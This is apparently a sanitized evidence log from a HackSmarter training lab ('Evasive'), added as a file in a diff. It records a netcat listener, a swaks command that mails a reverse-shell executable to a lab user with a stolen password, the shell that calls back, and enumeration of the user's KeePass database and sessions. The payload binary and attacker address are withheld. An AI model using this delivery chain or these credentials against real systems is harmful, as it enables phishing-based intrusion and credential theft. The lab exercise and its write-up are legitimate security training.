@@ -1,0 +1,73 @@
+Evasive (HackSmarter Labs) — Redacted Evidence: Internal Mail and alfonso Shell
+===============================================================================
+
+Host: 10.0.17.193 (winserver01.hs)
+Source: lab console transcript, sanitized for public release.
+
+Attacker preparation
+--------------------
+A small reverse-shell executable was compiled locally as `0xb0b.exe`
+(x86-64 Windows PE; payload source/binary not published). A listener
+was started on the lab tunnel before sending:
+
+$ nc -lvnp 4445
+listening on [any] 4445 ...
+
+Sending the executable to alfonso as roger
+------------------------------------------
+$ swaks --to 'alfonso@winserver01.hs' --from 'roger@winserver01.hs' \
+    --header 'Subject: mail_doc - executable' \
+    --body 'Here is the executable you asked for:' \
+    --attach-type application/octet-stream \
+    --server 10.0.17.193 --port 25 --auth LOGIN \
+    --auth-user 'roger@winserver01.hs' --auth-password 'NewUser2025!' \
+    --attach @0xb0b.exe
+<-  250 Queued (1.5 seconds)
+<-  221 goodbye
+
+Callback
+--------
+connect to [<ATTACKER_IP>] from (UNKNOWN) [10.0.17.193] 49970
+SHELL-READY
+Microsoft Windows [Version 10.0.20348.4171]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\Windows\Tasks\mail> whoami
+winserver01\alfonso
+
+C:\Windows\Tasks\mail> hostname
+Winserver01
+
+C:\Windows\Tasks\mail> dir C:\Users\alfonso\Desktop
+10/12/2025  09:23 PM             1,604 merger_info.pdf
+10/12/2025  09:22 PM             2,308 Microsoft Edge.lnk
+
+C:\Windows\Tasks\mail> dir C:\Users\alfonso\Documents
+10/12/2025  10:16 PM             2,423 Database.kdbx
+10/12/2025  09:24 PM               133 mail.ps1
+
+C:\Windows\Tasks\mail> query session
+ SESSIONNAME       USERNAME                 ID  STATE   TYPE        DEVICE
+ services                                    0  Disc
+>console           alfonso                   1  Active
+ 31c5ce94259d...                        65536  Listen
+ rdp-tcp                                 65537  Listen
+
+C:\Windows\Tasks\mail> tasklist | findstr /i keepass
+KeePass.exe                   5516 Console                    1      5,128 K
+
+C:\Windows\Tasks\mail> whoami /groups | findstr /i Users
+BUILTIN\Remote Desktop Users           Alias   S-1-5-32-555 Mandatory group, Enabled by default, Enabled group
+BUILTIN\Users                          Alias   S-1-5-32-545 Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\Authenticated Users       Well-known group S-1-5-11 Mandatory group, Enabled by default, Enabled group
+
+Notes
+-----
+- The mail rule of engagement was respected: the only password tried against
+  the mail service was the single year-based default `NewUser2025!`.
+- alfonso runs mail processing from C:\Windows\Tasks\mail and opens the
+  attachment, giving a shell in the winserver01\alfonso context.
+- alfonso is a member of Remote Desktop Users and has an active console
+  session (Session 1) with KeePass.exe running.
+- The attacker tunnel/VPN address is redacted as <ATTACKER_IP>.
+- The payload binary is intentionally not published.
